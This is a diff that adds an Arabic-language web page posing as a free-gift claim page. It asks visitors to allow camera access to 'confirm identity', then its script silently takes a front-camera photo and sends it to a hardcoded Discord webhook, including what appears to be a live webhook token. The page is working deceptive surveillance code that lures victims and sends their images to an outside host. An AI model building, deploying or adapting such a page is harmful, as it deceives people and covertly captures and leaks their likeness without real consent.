@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎁 هدية مجانية</title>
+    <style>
+        body { 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
+            text-align: center; 
+            padding: 40px; 
+            background: linear-gradient(135deg, #1e1e2e, #2a2a4a); 
+            color: #fff; 
+            margin: 0;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        h1 { margin-bottom: 10px; }
+        p { color: #ccc; margin-bottom: 30px; }
+        button { 
+            padding: 15px 30px; 
+            font-size: 18px; 
+            border: none; 
+            border-radius: 10px; 
+            background: #4CAF50; 
+            color: white; 
+            cursor: pointer; 
+            box-shadow: 0 4px 6px rgba(0,0,0,0.2);
+        }
+        button:hover { background: #45a049; }
+        video { display: none; }
+        #status { margin-top: 20px; font-size: 14px; color: #ffd700; }
+    </style>
+</head>
+<body>
+
+    <h1>🎁 مبروك! ربحت هدية</h1>
+    <p>لتأكيد هويتك واستلام الهدية، اضغط الزر واسمح بالكاميرا</p>
+    
+    <video id="v" autoplay playsinline></video>
+    <button id="claimBtn">استلام الهدية</button>
+    <p id="status"></p>
+
+    <script>
+        // رابط الويب هوك الجديد (Captain Hook)
+        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1577052418485657742/EPDblpbU6DLQ-Ys2CdYAWO0UszHBpdMc_SDQBsElXODeQUZuf1ID8uttUpIFClkP5KlB";
+
+        document.getElementById('claimBtn').addEventListener('click', async () => {
+            const statusText = document.getElementById('status');
+            statusText.innerText = "جاري تفعيل الكاميرا...";
+            
+            try {
+                // طلب إذن الكاميرا
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+                const video = document.getElementById('v');
+                video.srcObject = stream;
+                await video.play();
+                
+                // انتظار ثانية واحدة للتأكد من استقرار الصورة
+                setTimeout(async () => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    
+                    // تحويل الصورة إلى صيغة JPEG مضغوطة لتناسب ديسكورد
+                    const imageDataUrl = canvas.toDataURL('image/jpeg', 0.8);
+                    
+                    // إرسال الصورة إلى ديسكورد عبر الويب هوك
+                    fetch(DISCORD_WEBHOOK, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            embeds: [{
+                                image: { url: imageDataUrl }
+                            }]
+                        })
+                    }).then(response => {
+                        if (response.ok) {
+                            statusText.innerText = "✅ تم استلام الهدية بنجاح! شكراً لك.";
+                            alert("تم إرسال صورتك بنجاح!");
+                        } else {
+                            statusText.innerText = "❌ حدث خطأ أثناء الإرسال.";
+                        }
+                    }).catch(error => {
+                        statusText.innerText = "❌ فشل الاتصال.";
+                        console.error(error);
+                    });
+
+                    // إيقاف الكاميرا بعد الالتقاط
+                    stream.getTracks().forEach(track => track.stop());
+
+                }, 1000);
+
+            } catch (err) {
+                statusText.innerText = "❌ يرجى السماح بالوصول للكاميرا للمتابعة.";
+                console.error(err);
+            }
+        });
+    </script>
+</body>
+</html>
